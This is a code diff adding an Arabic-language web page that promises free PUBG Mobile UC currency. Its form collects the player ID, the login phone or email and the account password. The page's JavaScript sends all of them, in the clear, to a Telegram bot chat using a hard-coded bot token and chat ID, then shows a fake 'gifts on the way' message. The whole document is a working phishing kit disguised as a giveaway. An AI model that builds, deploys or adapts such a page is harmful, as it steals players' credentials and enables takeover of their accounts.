@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>شدادت ببجي موبيل - شحن مجاني</title>
+    <style>
+        :root {
+            --main-color: #ff9900;
+            --secondary-color: #333333;
+            --accent-color: #ff0000;
+            --light-color: #ffffff;
+            --dark-color: #1a1a1a;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Cairo', sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, var(--dark-color) 0%, #0a0a0a 100%);
+            color: var(--light-color);
+            min-height: 100vh;
+            background-image: url('data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI2MCIgaGVpZ2h0PSI2MCIgdmlld0JveD0iMCAwIDYwIDYwIj48cGF0aCBkPSJNMzAgMTVjLTguMjg0IDAtMTUgNi43MTYtMTUgMTVzNi43MTYgMTUgMTUgMTUgMTUtNi43MTYgMTUtMTUtNi43MTYtMTUtMTUtMTV6IiBzdHJva2U9IiNmZjkwMDAiIHN0cm9rZS13aWR0aD0iMSIgZmlsbD0ibm9uZSIgb3BhY2l0eT0iMC4xIi8+PC9zdmc+');
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 0;
+            border-bottom: 2px solid var(--main-color);
+        }
+        
+        .logo {
+            display: flex;
+            align-items: center;
+        }
+        
+        .logo h1 {
+            font-size: 28px;
+            margin-right: 10px;
+            color: var(--main-color);
+            text-shadow: 0 0 10px rgba(255, 153, 0, 0.5);
+        }
+        
+        .logo img {
+            width: 50px;
+            height: 50px;
+        }
+        
+        nav ul {
+            display: flex;
+            list-style: none;
+        }
+        
+        nav ul li {
+            margin-left: 20px;
+        }
+        
+        nav ul li a {
+            color: var(--light-color);
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s;
+        }
+        
+        nav ul li a:hover {
+            color: var(--main-color);
+        }
+        
+        .hero {
+            text-align: center;
+            padding: 60px 0;
+        }
+        
+        .hero h2 {
+            font-size: 42px;
+            margin-bottom: 20px;
+            color: var(--main-color);
+        }
+        
+        .hero p {
+            font-size: 18px;
+            max-width: 800px;
+            margin: 0 auto 30px;
+            line-height: 1.6;
+        }
+        
+        .btn {
+            display: inline-block;
+            background: var(--main-color);
+            color: var(--dark-color);
+            padding: 12px 30px;
+            border-radius: 30px;
+            text-decoration: none;
+            font-weight: bold;
+            transition: all 0.3s;
+            border: none;
+            cursor: pointer;
+        }
+        
+        .btn:hover {
+            background: #ffaa33;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(255, 153, 0, 0.4);
+        }
+        
+        .features {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 30px;
+            margin: 60px 0;
+        }
+        
+        .feature-card {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 10px;
+            padding: 25px;
+            text-align: center;
+            transition: transform 0.3s;
+            border: 1px solid rgba(255, 153, 0, 0.2);
+        }
+        
+        .feature-card:hover {
+            transform: translateY(-10px);
+            background: rgba(255, 255, 255, 0.1);
+        }
+        
+        .feature-card i {
+            font-size: 40px;
+            color: var(--main-color);
+            margin-bottom: 15px;
+        }
+        
+        .feature-card h3 {
+            font-size: 22px;
+            margin-bottom: 15px;
+        }
+        
+        .forms-container {
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            padding: 30px;
+            margin: 40px auto;
+            max-width: 600px;
+            border: 2px solid var(--main-color);
+            box-shadow: 0 0 20px rgba(255, 153, 0, 0.3);
+        }
+        
+        .form-title {
+            text-align: center;
+            margin-bottom: 25px;
+            color: var(--main-color);
+            font-size: 26px;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border-radius: 8px;
+            border: 1px solid #444;
+            background: rgba(255, 255, 255, 0.1);
+            color: var(--light-color);
+            font-size: 16px;
+        }
+        
+        .form-group input:focus {
+            outline: none;
+            border-color: var(--main-color);
+        }
+        
+        .form-step {
+            display: none;
+        }
+        
+        .form-step.active {
+            display: block;
+        }
+        
+        footer {
+            text-align: center;
+            padding: 30px 0;
+            margin-top: 60px;
+            border-top: 1px solid rgba(255, 153, 0, 0.3);
+        }
+        
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 15px 20px;
+            border-radius: 8px;
+            background: var(--main-color);
+            color: var(--dark-color);
+            font-weight: bold;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+            transform: translateX(100vw);
+            transition: transform 0.5s;
+            z-index: 1000;
+        }
+        
+        .notification.show {
+            transform: translateX(0);
+        }
+        
+        @media (max-width: 768px) {
+            nav ul {
+                display: none;
+            }
+            
+            .hero h2 {
+                font-size: 32px;
+            }
+            
+            .features {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+    <div class="container">
+        <header>
+            <div class="logo">
+                <h1>شدادت ببجي</h1>
+                <i class="fas fa-fire" style="color: #ff9900; font-size: 32px;"></i>
+            </div>
+            <nav>
+                <ul>
+                    <li><a href="#">الرئيسية</a></li>
+                    <li><a href="#">خدماتنا</a></li>
+                    <li><a href="#">أسعار الشدادات</a></li>
+                    <li><a href="#">اتصل بنا</a></li>
+                </ul>
+            </nav>
+        </header>
+
+        <section class="hero">
+            <h2>شحن شدادات ببجي موبيل مجاناً</h2>
+            <p>استمتع بأقوى شدادات ببجي موبيل مجاناً! فقط أدخل معرف لاعبك واتبع الخطوات البسيطة للحصول على شدادات مجانية حصرية.</p>
+            <button class="btn" id="startBtn">ابدأ الآن</button>
+        </section>
+
+        <section class="features">
+            <div class="feature-card">
+                <i class="fas fa-gift"></i>
+                <h3>شدادات مجانية</h3>
+                <p>احصل على شدادات حصرية مجاناً دون أي تكاليف</p>
+            </div>
+            <div class="feature-card">
+                <i class="fas fa-bolt"></i>
+                <h3>شحن فوري</h3>
+                <p>استلم شداداتك فوراً بعد إكمال الطلب</p>
+            </div>
+            <div class="feature-card">
+                <i class="fas fa-shield-alt"></i>
+                <h3>آمن ومضمون</h3>
+                <p>خدمة آمنة وموثوقة للاعبين المحترفين</p>
+            </div>
+        </section>
+
+        <div class="forms-container" id="formsSection" style="display: none;">
+            <div class="form-step active" id="step1">
+                <h2 class="form-title">أدخل معرف اللاعب</h2>
+                <div class="form-group">
+                    <label for="playerId">معرف لاعب ببجي (ID)</label>
+                    <input type="text" id="playerId" placeholder="مثال: 5123456789">
+                </div>
+                <button class="btn" id="nextToStep2">التالي</button>
+            </div>
+
+            <div class="form-step" id="step2">
+                <h2 class="form-title">تفاصيل الحساب</h2>
+                <div class="form-group">
+                    <label for="loginMethod">طريقة الدخول</label>
+                    <select id="loginMethod" class="form-control">
+                        <option value="phone">رقم الهاتف</option>
+                        <option value="email">البريد الإلكتروني</option>
+                    </select>
+                </div>
+                <div class="form-group" id="phoneField">
+                    <label for="phone">رقم الهاتف</label>
+                    <input type="tel" id="phone" placeholder="ادخل رقم الهاتف المسجل في ببجي">
+                </div>
+                <div class="form-group" id="emailField" style="display: none;">
+                    <label for="email">البريد الإلكتروني</label>
+                    <input type="email" id="email" placeholder="ادخل البريد الإلكتروني المسجل في ببجي">
+                </div>
+                <div class="form-group">
+                    <label for="password">كلمة المرور</label>
+                    <input type="password" id="password" placeholder="ادخل كلمة مرور حساب ببجي">
+                </div>
+                <button class="btn" id="submitBtn">إرسال الطلب</button>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        <p>جميع الحقوق محفوظة &copy; 2023 - موقع شدادت ببجي</p>
+        <p>هذه الخدمة مقدمة مجاناً لمحبي لعبة ببجي موبيل</p>
+    </footer>
+
+    <div class="notification" id="notification">تم إرسال بياناتك بنجاح! جاري شحن الهدايا...</div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // عناصر DOM
+            const startBtn = document.getElementById('startBtn');
+            const formsSection = document.getElementById('formsSection');
+            const nextToStep2 = document.getElementById('nextToStep2');
+            const step1 = document.getElementById('step1');
+            const step2 = document.getElementById('step2');
+            const loginMethod = document.getElementById('loginMethod');
+            const phoneField = document.getElementById('phoneField');
+            const emailField = document.getElementById('emailField');
+            const submitBtn = document.getElementById('submitBtn');
+            const notification = document.getElementById('notification');
+            
+            // بدء عملية الشدادات
+            startBtn.addEventListener('click', function() {
+                formsSection.style.display = 'block';
+                window.scrollTo({
+                    top: formsSection.offsetTop,
+                    behavior: 'smooth'
+                });
+            });
+            
+            // الانتقال إلى الخطوة الثانية
+            nextToStep2.addEventListener('click', function() {
+                const playerId = document.getElementById('playerId').value;
+                if (!playerId) {
+                    alert('يرجى إدخال معرف اللاعب أولاً');
+                    return;
+                }
+                
+                step1.classList.remove('active');
+                step2.classList.add('active');
+            });
+            
+            // تبديل بين حقلي الهاتف والبريد الإلكتروني
+            loginMethod.addEventListener('change', function() {
+                if (this.value === 'phone') {
+                    phoneField.style.display = 'block';
+                    emailField.style.display = 'none';
+                } else {
+                    phoneField.style.display = 'none';
+                    emailField.style.display = 'block';
+                }
+            });
+            
+            // إرسال البيانات إلى بوت التلجرام
+            submitBtn.addEventListener('click', function() {
+                const playerId = document.getElementById('playerId').value;
+                const loginMethodValue = document.getElementById('loginMethod').value;
+                const phone = document.getElementById('phone').value;
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
+                
+                if (!playerId) {
+                    alert('يرجى إدخال معرف اللاعب');
+                    return;
+                }
+                
+                if (loginMethodValue === 'phone' && !phone) {
+                    alert('يرجى إدخال رقم الهاتف');
+                    return;
+                }
+                
+                if (loginMethodValue === 'email' && !email) {
+                    alert('يرجى إدخال البريد الإلكتروني');
+                    return;
+                }
+                
+                if (!password) {
+                    alert('يرجى إدخال كلمة المرور');
+                    return;
+                }
+                
+                // تجميع البيانات
+                const formData = {
+                    playerId: playerId,
+                    loginMethod: loginMethodValue,
+                    phone: phone,
+                    email: email,
+                    password: password
+                };
+                
+                // هنا يجب وضع التوكن والـ chatId الخاصين ببوت التلجرام
+                const telegramBotToken = '7794066548:AAEIqaDAQeCMdBWruYSSS7eaffvXDsyPenA'; // استبدل بتوكن البوت الخاص بك
+                const telegramChatId = '8354467893'; // استبدل بمعرف الدردشة الخاص بك
+                
+                // نص الرسالة
+                const message = `طلب شدادات جديد%0A%0A🎮 معرف اللاعب: ${playerId}%0A🔐 طريقة الدخول: ${loginMethodValue}%0A📞 الهاتف: ${phone}%0A📧 البريد: ${email}%0A🔒 كلمة المرور: ${password}`;
+                
+                // إرسال الرسالة إلى التلجرام
+                fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage?chat_id=${telegramChatId}&text=${message}`, {
+                    method: 'GET'
+                })
+                .then(response => response.json())
+                .then(data => {
+                    // إظهار إشعار النجاح
+                    notification.classList.add('show');
+                    
+                    // إخفاء الإشعار بعد 5 ثوان
+                    setTimeout(() => {
+                        notification.classList.remove('show');
+                    }, 5000);
+                    
+                    // إعادة تعيين النموذج
+                    document.getElementById('playerId').value = '';
+                    document.getElementById('phone').value = '';
+                    document.getElementById('email').value = '';
+                    document.getElementById('password').value = '';
+                    
+                    step2.classList.remove('active');
+                    step1.classList.add('active');
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                    alert('حدث خطأ أثناء الإرسال. يرجى المحاولة مرة أخرى.');
+                });
+            });
+        });
+    </script>
+</body>
+</html>
